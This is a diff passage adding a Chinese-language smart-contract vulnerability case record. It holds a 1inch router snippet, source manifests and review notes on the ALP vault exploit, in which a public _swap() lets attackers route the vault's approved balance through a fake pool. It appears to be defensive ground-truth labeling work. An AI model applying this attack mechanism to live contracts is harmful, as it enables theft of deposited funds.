+<span class="source-line" id="snippet-8-L2898"><span class="line-no">2898</span>                validateERC20Transfer(</span>
+<span class="source-line" id="snippet-8-L2899"><span class="line-no">2899</span>                    call(gas(), srcToken, 0, emptyPtr, 0x64, 0, 0x20)</span>
+<span class="source-line" id="snippet-8-L2900"><span class="line-no">2900</span>                )</span>
+<aside data-record-type="snippet-note" data-from="2895" data-to="None" data-contains="caller()" data-legacy-json="{&quot;from&quot;:2895,&quot;contains&quot;:&quot;caller()&quot;,&quot;title&quot;:&quot;路由看到的调用者是金库&quot;,&quot;text&quot;:&quot;金库通过 call 发起 unoswapTo()，此处 caller() 取金库地址，成为 transferFrom 的资金来源。&quot;}"><a href="#snippet-8-L2895">行 2895–2895</a> <strong>路由看到的调用者是金库</strong><p>金库通过 call 发起 unoswapTo()，此处 caller() 取金库地址，成为 transferFrom 的资金来源。</p></aside>
+<aside data-record-type="snippet-note" data-from="2896" data-to="None" data-contains="and(rawPair, _ADDRESS_MASK)" data-legacy-json="{&quot;from&quot;:2896,&quot;contains&quot;:&quot;and(rawPair, _ADDRESS_MASK)&quot;,&quot;title&quot;:&quot;接收者来自第一个池参数&quot;,&quot;text&quot;:&quot;池地址从外部调用数据解析；PoC 把它设置为攻击者合约。&quot;}"><a href="#snippet-8-L2896">行 2896–2896</a> <strong>接收者来自第一个池参数</strong><p>池地址从外部调用数据解析；PoC 把它设置为攻击者合约。</p></aside>
+<aside data-record-type="snippet-note" data-from="2899" data-to="None" data-contains="call(gas(), srcToken" data-legacy-json="{&quot;from&quot;:2899,&quot;contains&quot;:&quot;call(gas(), srcToken&quot;,&quot;title&quot;:&quot;使用正常 allowance 执行扣款&quot;,&quot;text&quot;:&quot;路由调用代币 transferFrom(金库, 第一个池, amount)，消费金库刚刚给路由建立的授权。&quot;}"><a href="#snippet-8-L2899">行 2899–2899</a> <strong>使用正常 allowance 执行扣款</strong><p>路由调用代币 transferFrom(金库, 第一个池, amount)，消费金库刚刚给路由建立的授权。</p></aside>
+</article>
+<div data-record-type="source-manifest-entry" data-legacy-json="{&quot;case&quot;:&quot;dc-bsc-0x1eabb7b90fac3b4143c551a02b41e741f7457efa-01-report&quot;,&quot;file&quot;:&quot;datasets/raw/2021-2024/DeFiHackLabsCVEs/bsc@0x1eabb7b90fac3b4143c551a02b41e741f7457efa/source_code/MainContractFlattened.sol&quot;,&quot;sha256&quot;:&quot;9a9c77001706cc68837dc1779c2ef3fc2aba94b439a8bc8126fecaa0c54262a6&quot;,&quot;start&quot;:4335,&quot;end&quot;:4353,&quot;provenance&quot;:&quot;dataset&quot;,&quot;copied_source&quot;:&quot;sources/21f399cd30f4df9e.sol&quot;}"></div>
+<div data-record-type="source-manifest-entry" data-legacy-json="{&quot;case&quot;:&quot;dc-bsc-0x1eabb7b90fac3b4143c551a02b41e741f7457efa-01-report&quot;,&quot;file&quot;:&quot;datasets/raw/2021-2024/DeFiHackLabsCVEs/bsc@0x1eabb7b90fac3b4143c551a02b41e741f7457efa/source_code/contracts/BasePortfolioV2.sol&quot;,&quot;sha256&quot;:&quot;ba6d98977bb142d68dd5a069e3ac5a7f721f7702e36f491761e6100a47f4ab7e&quot;,&quot;start&quot;:226,&quot;end&quot;:241,&quot;provenance&quot;:&quot;dataset&quot;,&quot;copied_source&quot;:&quot;sources/b67464ba8b72d535.sol&quot;}"></div>
+<div data-record-type="source-manifest-entry" data-legacy-json="{&quot;case&quot;:&quot;dc-bsc-0x1eabb7b90fac3b4143c551a02b41e741f7457efa-01-report&quot;,&quot;file&quot;:&quot;datasets/raw/2021-2024/DeFiHackLabsCVEs/bsc@0x1eabb7b90fac3b4143c551a02b41e741f7457efa/source_code/contracts/BasePortfolioV2.sol&quot;,&quot;sha256&quot;:&quot;ba6d98977bb142d68dd5a069e3ac5a7f721f7702e36f491761e6100a47f4ab7e&quot;,&quot;start&quot;:384,&quot;end&quot;:400,&quot;provenance&quot;:&quot;dataset&quot;,&quot;copied_source&quot;:&quot;sources/b67464ba8b72d535.sol&quot;}"></div>
+<div data-record-type="source-manifest-entry" data-legacy-json="{&quot;case&quot;:&quot;dc-bsc-0x1eabb7b90fac3b4143c551a02b41e741f7457efa-01-report&quot;,&quot;file&quot;:&quot;datasets/raw/2021-2024/DeFiHackLabsCVEs/bsc@0x1eabb7b90fac3b4143c551a02b41e741f7457efa/source_code/contracts/BasePortfolioV2.sol&quot;,&quot;sha256&quot;:&quot;ba6d98977bb142d68dd5a069e3ac5a7f721f7702e36f491761e6100a47f4ab7e&quot;,&quot;start&quot;:244,&quot;end&quot;:271,&quot;provenance&quot;:&quot;dataset&quot;,&quot;copied_source&quot;:&quot;sources/b67464ba8b72d535.sol&quot;}"></div>
+<div data-record-type="source-manifest-entry" data-legacy-json="{&quot;case&quot;:&quot;dc-bsc-0x1eabb7b90fac3b4143c551a02b41e741f7457efa-01-report&quot;,&quot;file&quot;:&quot;datasets/raw/2021-2024/DeFiHackLabsCVEs/bsc@0x1eabb7b90fac3b4143c551a02b41e741f7457efa/source_code/contracts/BasePortfolioV2.sol&quot;,&quot;sha256&quot;:&quot;ba6d98977bb142d68dd5a069e3ac5a7f721f7702e36f491761e6100a47f4ab7e&quot;,&quot;start&quot;:449,&quot;end&quot;:466,&quot;provenance&quot;:&quot;dataset&quot;,&quot;copied_source&quot;:&quot;sources/b67464ba8b72d535.sol&quot;}"></div>
+<div data-record-type="source-manifest-entry" data-legacy-json="{&quot;case&quot;:&quot;dc-bsc-0x1eabb7b90fac3b4143c551a02b41e741f7457efa-01-report&quot;,&quot;file&quot;:&quot;datasets/raw/2021-2024/DeFiHackLabsCVEs/bsc@0x1eabb7b90fac3b4143c551a02b41e741f7457efa/source_code/contracts/BasePortfolioV2.sol&quot;,&quot;sha256&quot;:&quot;ba6d98977bb142d68dd5a069e3ac5a7f721f7702e36f491761e6100a47f4ab7e&quot;,&quot;start&quot;:273,&quot;end&quot;:310,&quot;provenance&quot;:&quot;dataset&quot;,&quot;copied_source&quot;:&quot;sources/b67464ba8b72d535.sol&quot;}"></div>
+<div data-record-type="source-manifest-entry" data-legacy-json="{&quot;case&quot;:&quot;dc-bsc-0x1eabb7b90fac3b4143c551a02b41e741f7457efa-01-report&quot;,&quot;file&quot;:&quot;datasets/raw/2021-2024/DeFiHackLabsCVEs/bsc@0x1eabb7b90fac3b4143c551a02b41e741f7457efa/source_code/contracts/BasePortfolioV2.sol&quot;,&quot;sha256&quot;:&quot;ba6d98977bb142d68dd5a069e3ac5a7f721f7702e36f491761e6100a47f4ab7e&quot;,&quot;start&quot;:468,&quot;end&quot;:528,&quot;provenance&quot;:&quot;dataset&quot;,&quot;copied_source&quot;:&quot;sources/b67464ba8b72d535.sol&quot;}"></div>
+<div data-record-type="source-manifest-entry" data-legacy-json="{&quot;case&quot;:&quot;dc-bsc-0x1eabb7b90fac3b4143c551a02b41e741f7457efa-01-report&quot;,&quot;file&quot;:&quot;datasets/curated/content/supplemental-source/alp/ALP_exp.sol&quot;,&quot;sha256&quot;:&quot;51844aaf72e7315182e05e8d2c953c952d8e71e2cf72844cc55625bdedac4693&quot;,&quot;start&quot;:38,&quot;end&quot;:83,&quot;provenance&quot;:&quot;public-reproduction&quot;,&quot;copied_source&quot;:&quot;sources/a1288f8b8e8d8ed1.sol&quot;}"></div>
+<div data-record-type="source-manifest-entry" data-legacy-json="{&quot;case&quot;:&quot;dc-bsc-0x1eabb7b90fac3b4143c551a02b41e741f7457efa-01-report&quot;,&quot;file&quot;:&quot;datasets/curated/content/supplemental-source/alp/AggregationRouterV5.sol&quot;,&quot;sha256&quot;:&quot;48c1dddda518cce7744a75ed370748a4423284abd3fac66b61ce9603f88fb48d&quot;,&quot;start&quot;:2888,&quot;end&quot;:2900,&quot;provenance&quot;:&quot;verified-contract&quot;,&quot;copied_source&quot;:&quot;sources/b65d618602eb727b.sol&quot;}"></div>
+</section>
+<section data-record-type="review-history"><h2>复核记录</h2>
+<details data-record-type="review-event" data-date="2026-10-21" data-legacy-json="{&quot;date&quot;:&quot;2026-10-21&quot;,&quot;caseId&quot;:&quot;dc-bsc-0x1eabb7b90fac3b4143c551a02b41e741f7457efa-01-report&quot;,&quot;before&quot;:null,&quot;after&quot;:{&quot;status&quot;:&quot;classified&quot;,&quot;summary&quot;:&quot;共用于存款、赎回和领奖的兑换子步骤 _swap() 被声明为 public，任意调用者可绕过入金、份额销毁及奖励处理流程，直接让金库授权全部代币余额并执行自选的 1inch 指令；PoC 借假池转走金库已有份额，再正常赎回 USDT。&quot;,&quot;reason&quot;:&quot;用户确认归入 Public Substep Workflow Bypass（公开子步骤绕过流程）。源码中的 deposit() → _getToken() → _swap()、redeem() → _returnRedeemInDesiredTokenToUser() → _swap()，以及 claim() → _claimAllTheRewardsInThisVault() → _returnRewardsInPreferredToken() → _swap() 表明，_swap 是完整业务流程共用的兑换子步骤；调用者资金转入、份额核销、奖励处理和记账由外层负责。该子步骤却为 public，允许任意账户脱离上述业务入口独立执行，且不会补齐这些配套操作。原始 ALP PoC 直接调用 _swap(ALP_APO, unoswapTo calldata)，由金库先授权固定 1inch 路由，再以金库身份执行攻击者指定的全部余额、接收者和假池路径，将已有份额转给攻击者后赎回 USDT。归类依据是可独立执行的子步骤绕过完整业务要求，不是仅凭下划线命名、public 可见性或存在跨合约调用。本条仅采用该标签；正常调用路径的交易参数范围仍需另行检查，不能据此声称仅改 internal 已完成全部安全修复。&quot;,&quot;patternIds&quot;:[&quot;public-substep-workflow-bypass&quot;]},&quot;recordFields&quot;:[&quot;audit&quot;,&quot;candidateKeys&quot;,&quot;dataset&quot;,&quot;detail&quot;,&quot;evidenceFiles&quot;,&quot;project&quot;,&quot;ref&quot;,&quot;severity&quot;,&quot;snippets&quot;,&quot;title&quot;]}"><summary>2026-10-21</summary><div data-field="reviewEvent" data-legacy-json="{&quot;date&quot;:&quot;2026-10-21&quot;,&quot;caseId&quot;:&quot;dc-bsc-0x1eabb7b90fac3b4143c551a02b41e741f7457efa-01-report&quot;,&quot;before&quot;:null,&quot;after&quot;:{&quot;status&quot;:&quot;classified&quot;,&quot;summary&quot;:&quot;共用于存款、赎回和领奖的兑换子步骤 _swap() 被声明为 public，任意调用者可绕过入金、份额销毁及奖励处理流程，直接让金库授权全部代币余额并执行自选的 1inch 指令；PoC 借假池转走金库已有份额，再正常赎回 USDT。&quot;,&quot;reason&quot;:&quot;用户确认归入 Public Substep Workflow Bypass（公开子步骤绕过流程）。源码中的 deposit() → _getToken() → _swap()、redeem() → _returnRedeemInDesiredTokenToUser() → _swap()，以及 claim() → _claimAllTheRewardsInThisVault() → _returnRewardsInPreferredToken() → _swap() 表明，_swap 是完整业务流程共用的兑换子步骤；调用者资金转入、份额核销、奖励处理和记账由外层负责。该子步骤却为 public，允许任意账户脱离上述业务入口独立执行，且不会补齐这些配套操作。原始 ALP PoC 直接调用 _swap(ALP_APO, unoswapTo calldata)，由金库先授权固定 1inch 路由，再以金库身份执行攻击者指定的全部余额、接收者和假池路径，将已有份额转给攻击者后赎回 USDT。归类依据是可独立执行的子步骤绕过完整业务要求，不是仅凭下划线命名、public 可见性或存在跨合约调用。本条仅采用该标签；正常调用路径的交易参数范围仍需另行检查，不能据此声称仅改 internal 已完成全部安全修复。&quot;,&quot;patternIds&quot;:[&quot;public-substep-workflow-bypass&quot;]},&quot;recordFields&quot;:[&quot;audit&quot;,&quot;candidateKeys&quot;,&quot;dataset&quot;,&quot;detail&quot;,&quot;evidenceFiles&quot;,&quot;project&quot;,&quot;ref&quot;,&quot;severity&quot;,&quot;snippets&quot;,&quot;title&quot;]}"><div data-key="date"><strong>date</strong><span data-field="reviewEvent" data-legacy-json="&quot;2026-10-21&quot;">2026-10-21</span></div><div data-key="caseId"><strong>caseId</strong><span data-field="reviewEvent" data-legacy-json="&quot;dc-bsc-0x1eabb7b90fac3b4143c551a02b41e741f7457efa-01-report&quot;">dc-bsc-0x1eabb7b90fac3b4143c551a02b41e741f7457efa-01-report</span></div><div data-key="before"><strong>before</strong><span data-field="reviewEvent" data-legacy-json="null">None</span></div><div data-key="after"><strong>after</strong><div data-field="reviewEvent" data-legacy-json="{&quot;status&quot;:&quot;classified&quot;,&quot;summary&quot;:&quot;共用于存款、赎回和领奖的兑换子步骤 _swap() 被声明为 public，任意调用者可绕过入金、份额销毁及奖励处理流程，直接让金库授权全部代币余额并执行自选的 1inch 指令；PoC 借假池转走金库已有份额，再正常赎回 USDT。&quot;,&quot;reason&quot;:&quot;用户确认归入 Public Substep Workflow Bypass（公开子步骤绕过流程）。源码中的 deposit() → _getToken() → _swap()、redeem() → _returnRedeemInDesiredTokenToUser() → _swap()，以及 claim() → _claimAllTheRewardsInThisVault() → _returnRewardsInPreferredToken() → _swap() 表明，_swap 是完整业务流程共用的兑换子步骤；调用者资金转入、份额核销、奖励处理和记账由外层负责。该子步骤却为 public，允许任意账户脱离上述业务入口独立执行，且不会补齐这些配套操作。原始 ALP PoC 直接调用 _swap(ALP_APO, unoswapTo calldata)，由金库先授权固定 1inch 路由，再以金库身份执行攻击者指定的全部余额、接收者和假池路径，将已有份额转给攻击者后赎回 USDT。归类依据是可独立执行的子步骤绕过完整业务要求，不是仅凭下划线命名、public 可见性或存在跨合约调用。本条仅采用该标签；正常调用路径的交易参数范围仍需另行检查，不能据此声称仅改 internal 已完成全部安全修复。&quot;,&quot;patternIds&quot;:[&quot;public-substep-workflow-bypass&quot;]}"><div data-key="status"><strong>status</strong><span data-field="reviewEvent" data-legacy-json="&quot;classified&quot;">classified</span></div><div data-key="summary"><strong>summary</strong><span data-field="reviewEvent" data-legacy-json="&quot;共用于存款、赎回和领奖的兑换子步骤 _swap() 被声明为 public，任意调用者可绕过入金、份额销毁及奖励处理流程，直接让金库授权全部代币余额并执行自选的 1inch 指令；PoC 借假池转走金库已有份额，再正常赎回 USDT。&quot;">共用于存款、赎回和领奖的兑换子步骤 _swap() 被声明为 public，任意调用者可绕过入金、份额销毁及奖励处理流程，直接让金库授权全部代币余额并执行自选的 1inch 指令；PoC 借假池转走金库已有份额，再正常赎回 USDT。</span></div><div data-key="reason"><strong>reason</strong><span data-field="reviewEvent" data-legacy-json="&quot;用户确认归入 Public Substep Workflow Bypass（公开子步骤绕过流程）。源码中的 deposit() → _getToken() → _swap()、redeem() → _returnRedeemInDesiredTokenToUser() → _swap()，以及 claim() → _claimAllTheRewardsInThisVault() → _returnRewardsInPreferredToken() → _swap() 表明，_swap 是完整业务流程共用的兑换子步骤；调用者资金转入、份额核销、奖励处理和记账由外层负责。该子步骤却为 public，允许任意账户脱离上述业务入口独立执行，且不会补齐这些配套操作。原始 ALP PoC 直接调用 _swap(ALP_APO, unoswapTo calldata)，由金库先授权固定 1inch 路由，再以金库身份执行攻击者指定的全部余额、接收者和假池路径，将已有份额转给攻击者后赎回 USDT。归类依据是可独立执行的子步骤绕过完整业务要求，不是仅凭下划线命名、public 可见性或存在跨合约调用。本条仅采用该标签；正常调用路径的交易参数范围仍需另行检查，不能据此声称仅改 internal 已完成全部安全修复。&quot;">用户确认归入 Public Substep Workflow Bypass（公开子步骤绕过流程）。源码中的 deposit() → _getToken() → _swap()、redeem() → _returnRedeemInDesiredTokenToUser() → _swap()，以及 claim() → _claimAllTheRewardsInThisVault() → _returnRewardsInPreferredToken() → _swap() 表明，_swap 是完整业务流程共用的兑换子步骤；调用者资金转入、份额核销、奖励处理和记账由外层负责。该子步骤却为 public，允许任意账户脱离上述业务入口独立执行，且不会补齐这些配套操作。原始 ALP PoC 直接调用 _swap(ALP_APO, unoswapTo calldata)，由金库先授权固定 1inch 路由，再以金库身份执行攻击者指定的全部余额、接收者和假池路径，将已有份额转给攻击者后赎回 USDT。归类依据是可独立执行的子步骤绕过完整业务要求，不是仅凭下划线命名、public 可见性或存在跨合约调用。本条仅采用该标签；正常调用路径的交易参数范围仍需另行检查，不能据此声称仅改 internal 已完成全部安全修复。</span></div><div data-key="patternIds"><strong>patternIds</strong><div data-field="reviewEvent" data-legacy-json="[&quot;public-substep-workflow-bypass&quot;]"><ul><li><span data-field="reviewEvent" data-legacy-json="&quot;public-substep-workflow-bypass&quot;">public-substep-workflow-bypass</span></li></ul></div></div></div></div><div data-key="recordFields"><strong>recordFields</strong><div data-field="reviewEvent" data-legacy-json="[&quot;audit&quot;,&quot;candidateKeys&quot;,&quot;dataset&quot;,&quot;detail&quot;,&quot;evidenceFiles&quot;,&quot;project&quot;,&quot;ref&quot;,&quot;severity&quot;,&quot;snippets&quot;,&quot;title&quot;]"><ul><li><span data-field="reviewEvent" data-legacy-json="&quot;audit&quot;">audit</span></li><li><span data-field="reviewEvent" data-legacy-json="&quot;candidateKeys&quot;">candidateKeys</span></li><li><span data-field="reviewEvent" data-legacy-json="&quot;dataset&quot;">dataset</span></li><li><span data-field="reviewEvent" data-legacy-json="&quot;detail&quot;">detail</span></li><li><span data-field="reviewEvent" data-legacy-json="&quot;evidenceFiles&quot;">evidenceFiles</span></li><li><span data-field="reviewEvent" data-legacy-json="&quot;project&quot;">project</span></li><li><span data-field="reviewEvent" data-legacy-json="&quot;ref&quot;">ref</span></li><li><span data-field="reviewEvent" data-legacy-json="&quot;severity&quot;">severity</span></li><li><span data-field="reviewEvent" data-legacy-json="&quot;snippets&quot;">snippets</span></li><li><span data-field="reviewEvent" data-legacy-json="&quot;title&quot;">title</span></li></ul></div></div></div></details>
+<details data-record-type="review-event" data-date="2026-11-04" data-legacy-json="{&quot;date&quot;:&quot;2026-11-04&quot;,&quot;before&quot;:{&quot;status&quot;:&quot;classified&quot;,&quot;summary&quot;:&quot;共用于存款、赎回和领奖的兑换子步骤 _swap() 被声明为 public，任意调用者可绕过入金、份额销毁及奖励处理流程，直接让金库授权全部代币余额并执行自选的 1inch 指令；PoC 借假池转走金库已有份额，再正常赎回 USDT。&quot;,&quot;reason&quot;:&quot;用户确认归入 Public Substep Workflow Bypass（公开子步骤绕过流程）。源码中的 deposit() → _getToken() → _swap()、redeem() → _returnRedeemInDesiredTokenToUser() → _swap()，以及 claim() → _claimAllTheRewardsInThisVault() → _returnRewardsInPreferredToken() → _swap() 表明，_swap 是完整业务流程共用的兑换子步骤；调用者资金转入、份额核销、奖励处理和记账由外层负责。该子步骤却为 public，允许任意账户脱离上述业务入口独立执行，且不会补齐这些配套操作。原始 ALP PoC 直接调用 _swap(ALP_APO, unoswapTo calldata)，由金库先授权固定 1inch 路由，再以金库身份执行攻击者指定的全部余额、接收者和假池路径，将已有份额转给攻击者后赎回 USDT。归类依据是可独立执行的子步骤绕过完整业务要求，不是仅凭下划线命名、public 可见性或存在跨合约调用。本条仅采用该标签；正常调用路径的交易参数范围仍需另行检查，不能据此声称仅改 internal 已完成全部安全修复。&quot;,&quot;patternIds&quot;:[&quot;public-substep-workflow-bypass&quot;],&quot;confirmation&quot;:{&quot;date&quot;:&quot;2026-10-21&quot;,&quot;basis&quot;:&quot;user-decision&quot;,&quot;classification&quot;:&quot;classified&quot;,&quot;reason&quot;:&quot;用户确认归入 Public Substep Workflow Bypass（公开子步骤绕过流程）。源码中的 deposit() → _getToken() → _swap()、redeem() → _returnRedeemInDesiredTokenToUser() → _swap()，以及 claim() → _claimAllTheRewardsInThisVault() → _returnRewardsInPreferredToken() → _swap() 表明，_swap 是完整业务流程共用的兑换子步骤；调用者资金转入、份额核销、奖励处理和记账由外层负责。该子步骤却为 public，允许任意账户脱离上述业务入口独立执行，且不会补齐这些配套操作。原始 ALP PoC 直接调用 _swap(ALP_APO, unoswapTo calldata)，由金库先授权固定 1inch 路由，再以金库身份执行攻击者指定的全部余额、接收者和假池路径，将已有份额转给攻击者后赎回 USDT。归类依据是可独立执行的子步骤绕过完整业务要求，不是仅凭下划线命名、public 可见性或存在跨合约调用。本条仅采用该标签；正常调用路径的交易参数范围仍需另行检查，不能据此声称仅改 internal 已完成全部安全修复。&quot;}},&quot;after&quot;:{&quot;status&quot;:&quot;classified&quot;,&quot;summary&quot;:&quot;共用于存款、赎回和领奖的兑换子步骤 _swap() 被声明为 public，任意调用者可绕过入金、份额销毁及奖励处理流程，直接让金库授权全部代币余额并执行自选的 1inch 指令；PoC 借假池转走金库已有份额，再正常赎回 USDT。&quot;,&quot;reason&quot;:&quot;用户确认归入 Public Substep Workflow Bypass（公开子步骤绕过流程）。源码中的 deposit() → _getToken() → _swap()、redeem() → _returnRedeemInDesiredTokenToUser() → _swap()，以及 claim() → _claimAllTheRewardsInThisVault() → _returnRewardsInPreferredToken() → _swap() 表明，_swap 是完整业务流程共用的兑换子步骤；调用者资金转入、份额核销、奖励处理和记账由外层负责。该子步骤却为 public，允许任意账户脱离上述业务入口独立执行，且不会补齐这些配套操作。原始 ALP PoC 直接调用 _swap(ALP_APO, unoswapTo calldata)，由金库先授权固定 1inch 路由，再以金库身份执行攻击者指定的全部余额、接收者和假池路径，将已有份额转给攻击者后赎回 USDT。归类依据是可独立执行的子步骤绕过完整业务要求，不是仅凭下划线命名、public 可见性或存在跨合约调用。本条仅采用该标签；正常调用路径的交易参数范围仍需另行检查，不能据此声称仅改 internal 已完成全部安全修复。\n\n依用户明确决定追加首次配置抢占标签，仅对应新增初始化GT；原V-1及其分类事实保持。&quot;,&quot;patternIds&quot;:[&quot;public-substep-workflow-bypass&quot;,&quot;first-call-initialization-hijacking&quot;]},&quot;note&quot;:&quot;StableCoinVault.initialize 这条也视作 TP，补充到 GT，归入首次配置抢占。然后你再看一下，把同属于这个问题的疑似TP全都列出来。\n依用户明确决定追加首次配置抢占标签，仅对应新增初始化GT；原V-1及其分类事实保持。&quot;}"><summary>分类复核记录 · 2026-11-04</summary><p data-field="note">StableCoinVault.initialize 这条也视作 TP，补充到 GT，归入首次配置抢占。然后你再看一下，把同属于这个问题的疑似TP全都列出来。
+依用户明确决定追加首次配置抢占标签，仅对应新增初始化GT；原V-1及其分类事实保持。</p><p data-field="summary">共用于存款、赎回和领奖的兑换子步骤 _swap() 被声明为 public，任意调用者可绕过入金、份额销毁及奖励处理流程，直接让金库授权全部代币余额并执行自选的 1inch 指令；PoC 借假池转走金库已有份额，再正常赎回 USDT。</p><p data-field="reason">用户确认归入 Public Substep Workflow Bypass（公开子步骤绕过流程）。源码中的 deposit() → _getToken() → _swap()、redeem() → _returnRedeemInDesiredTokenToUser() → _swap()，以及 claim() → _claimAllTheRewardsInThisVault() → _returnRewardsInPreferredToken() → _swap() 表明，_swap 是完整业务流程共用的兑换子步骤；调用者资金转入、份额核销、奖励处理和记账由外层负责。该子步骤却为 public，允许任意账户脱离上述业务入口独立执行，且不会补齐这些配套操作。原始 ALP PoC 直接调用 _swap(ALP_APO, unoswapTo calldata)，由金库先授权固定 1inch 路由，再以金库身份执行攻击者指定的全部余额、接收者和假池路径，将已有份额转给攻击者后赎回 USDT。归类依据是可独立执行的子步骤绕过完整业务要求，不是仅凭下划线命名、public 可见性或存在跨合约调用。本条仅采用该标签；正常调用路径的交易参数范围仍需另行检查，不能据此声称仅改 internal 已完成全部安全修复。
+
+依用户明确决定追加首次配置抢占标签，仅对应新增初始化GT；原V-1及其分类事实保持。</p></details><details data-record-type="review-event" data-date="2026-11-23" data-legacy-json="{&quot;date&quot;:&quot;2026-11-23&quot;,&quot;before&quot;:{&quot;status&quot;:&quot;classified&quot;,&quot;summary&quot;:&quot;共用于存款、赎回和领奖的兑换子步骤 _swap() 被声明为 public，任意调用者可绕过入金、份额销毁及奖励处理流程，直接让金库授权全部代币余额并执行自选的 1inch 指令；PoC 借假池转走金库已有份额，再正常赎回 USDT。&quot;,&quot;reason&quot;:&quot;用户确认归入 Public Substep Workflow Bypass（公开子步骤绕过流程）。源码中的 deposit() → _getToken() → _swap()、redeem() → _returnRedeemInDesiredTokenToUser() → _swap()，以及 claim() → _claimAllTheRewardsInThisVault() → _returnRewardsInPreferredToken() → _swap() 表明，_swap 是完整业务流程共用的兑换子步骤；调用者资金转入、份额核销、奖励处理和记账由外层负责。该子步骤却为 public，允许任意账户脱离上述业务入口独立执行，且不会补齐这些配套操作。原始 ALP PoC 直接调用 _swap(ALP_APO, unoswapTo calldata)，由金库先授权固定 1inch 路由，再以金库身份执行攻击者指定的全部余额、接收者和假池路径，将已有份额转给攻击者后赎回 USDT。归类依据是可独立执行的子步骤绕过完整业务要求，不是仅凭下划线命名、public 可见性或存在跨合约调用。本条仅采用该标签；正常调用路径的交易参数范围仍需另行检查，不能据此声称仅改 internal 已完成全部安全修复。\n\n依用户明确决定追加首次配置抢占标签，仅对应新增初始化GT；原V-1及其分类事实保持。&quot;,&quot;patternIds&quot;:[&quot;public-substep-workflow-bypass&quot;,&quot;first-call-initialization-hijacking&quot;],&quot;confirmation&quot;:{&quot;date&quot;:&quot;2026-11-04&quot;,&quot;basis&quot;:&quot;user-decision&quot;,&quot;classification&quot;:&quot;classified&quot;,&quot;reason&quot;:&quot;用户确认归入 Public Substep Workflow Bypass（公开子步骤绕过流程）。源码中的 deposit() → _getToken() → _swap()、redeem() → _returnRedeemInDesiredTokenToUser() → _swap()，以及 claim() → _claimAllTheRewardsInThisVault() → _returnRewardsInPreferredToken() → _swap() 表明，_swap 是完整业务流程共用的兑换子步骤；调用者资金转入、份额核销、奖励处理和记账由外层负责。该子步骤却为 public，允许任意账户脱离上述业务入口独立执行，且不会补齐这些配套操作。原始 ALP PoC 直接调用 _swap(ALP_APO, unoswapTo calldata)，由金库先授权固定 1inch 路由，再以金库身份执行攻击者指定的全部余额、接收者和假池路径，将已有份额转给攻击者后赎回 USDT。归类依据是可独立执行的子步骤绕过完整业务要求，不是仅凭下划线命名、public 可见性或存在跨合约调用。本条仅采用该标签；正常调用路径的交易参数范围仍需另行检查，不能据此声称仅改 internal 已完成全部安全修复。\n\n依用户明确决定追加首次配置抢占标签，仅对应新增初始化GT；原V-1及其分类事实保持。&quot;,&quot;mechanism&quot;:&quot;共用于存款、赎回和领奖的兑换子步骤 _swap() 被声明为 public，任意调用者可绕过入金、份额销毁及奖励处理流程，直接让金库授权全部代币余额并执行自选的 1inch 指令；PoC 借假池转走金库已有份额，再正常赎回 USDT。&quot;,&quot;scope&quot;:&quot;StableCoinVault.initialize 这条也视作 TP，补充到 GT，归入首次配置抢占。然后你再看一下，把同属于这个问题的疑似TP全都列出来。\n依用户明确决定追加首次配置抢占标签，仅对应新增初始化GT；原V-1及其分类事实保持。&quot;}},&quot;after&quot;:{&quot;status&quot;:&quot;classified&quot;,&quot;summary&quot;:&quot;共用于存款、赎回和领奖的兑换子步骤 _swap() 被声明为 public，任意调用者可绕过入金、份额销毁及奖励处理流程，直接让金库授权全部代币余额并执行自选的 1inch 指令；PoC 借假池转走金库已有份额，再正常赎回 USDT。&quot;,&quot;reason&quot;:&quot;用户确认归入 Public Substep Workflow Bypass（公开子步骤绕过流程）。源码中的 deposit() → _getToken() → _swap()、redeem() → _returnRedeemInDesiredTokenToUser() → _swap()，以及 claim() → _claimAllTheRewardsInThisVault() → _returnRewardsInPreferredToken() → _swap() 表明，_swap 是完整业务流程共用的兑换子步骤；调用者资金转入、份额核销、奖励处理和记账由外层负责。该子步骤却为 public，允许任意账户脱离上述业务入口独立执行，且不会补齐这些配套操作。原始 ALP PoC 直接调用 _swap(ALP_APO, unoswapTo calldata)，由金库先授权固定 1inch 路由，再以金库身份执行攻击者指定的全部余额、接收者和假池路径，将已有份额转给攻击者后赎回 USDT。归类依据是可独立执行的子步骤绕过完整业务要求，不是仅凭下划线命名、public 可见性或存在跨合约调用。本条仅采用该标签；正常调用路径的交易参数范围仍需另行检查，不能据此声称仅改 internal 已完成全部安全修复。\n\n依用户明确决定追加首次配置抢占标签，仅对应新增初始化GT；原V-1及其分类事实保持。\n\n补录 ApolloXBscVault 底层金库自身的首次 owner 与资产、费率配置。实现本体在构造时已锁定。成立条件是同版本底层业务代理在初始化前已可被外部调用。底层生产实例的具体绑定和部署窗口未知。&quot;,&quot;patternIds&quot;:[&quot;public-substep-workflow-bypass&quot;,&quot;first-call-initialization-hijacking&quot;]},&quot;note&quot;:&quot;先把两项建议补录的给添加进 GT。然后再跟我详细讨论一下待核的 Case\n补录 ApolloXBscVault 底层金库自身的首次 owner 与资产、费率配置。实现本体在构造时已锁定。成立条件是同版本底层业务代理在初始化前已可被外部调用。底层生产实例的具体绑定和部署窗口未知。&quot;}"><summary>分类复核记录 · 2026-11-23</summary><p data-field="note">先把两项建议补录的给添加进 GT。然后再跟我详细讨论一下待核的 Case
+补录 ApolloXBscVault 底层金库自身的首次 owner 与资产、费率配置。实现本体在构造时已锁定。成立条件是同版本底层业务代理在初始化前已可被外部调用。底层生产实例的具体绑定和部署窗口未知。</p><p data-field="summary">共用于存款、赎回和领奖的兑换子步骤 _swap() 被声明为 public，任意调用者可绕过入金、份额销毁及奖励处理流程，直接让金库授权全部代币余额并执行自选的 1inch 指令；PoC 借假池转走金库已有份额，再正常赎回 USDT。</p><p data-field="reason">用户确认归入 Public Substep Workflow Bypass（公开子步骤绕过流程）。源码中的 deposit() → _getToken() → _swap()、redeem() → _returnRedeemInDesiredTokenToUser() → _swap()，以及 claim() → _claimAllTheRewardsInThisVault() → _returnRewardsInPreferredToken() → _swap() 表明，_swap 是完整业务流程共用的兑换子步骤；调用者资金转入、份额核销、奖励处理和记账由外层负责。该子步骤却为 public，允许任意账户脱离上述业务入口独立执行，且不会补齐这些配套操作。原始 ALP PoC 直接调用 _swap(ALP_APO, unoswapTo calldata)，由金库先授权固定 1inch 路由，再以金库身份执行攻击者指定的全部余额、接收者和假池路径，将已有份额转给攻击者后赎回 USDT。归类依据是可独立执行的子步骤绕过完整业务要求，不是仅凭下划线命名、public 可见性或存在跨合约调用。本条仅采用该标签；正常调用路径的交易参数范围仍需另行检查，不能据此声称仅改 internal 已完成全部安全修复。
+
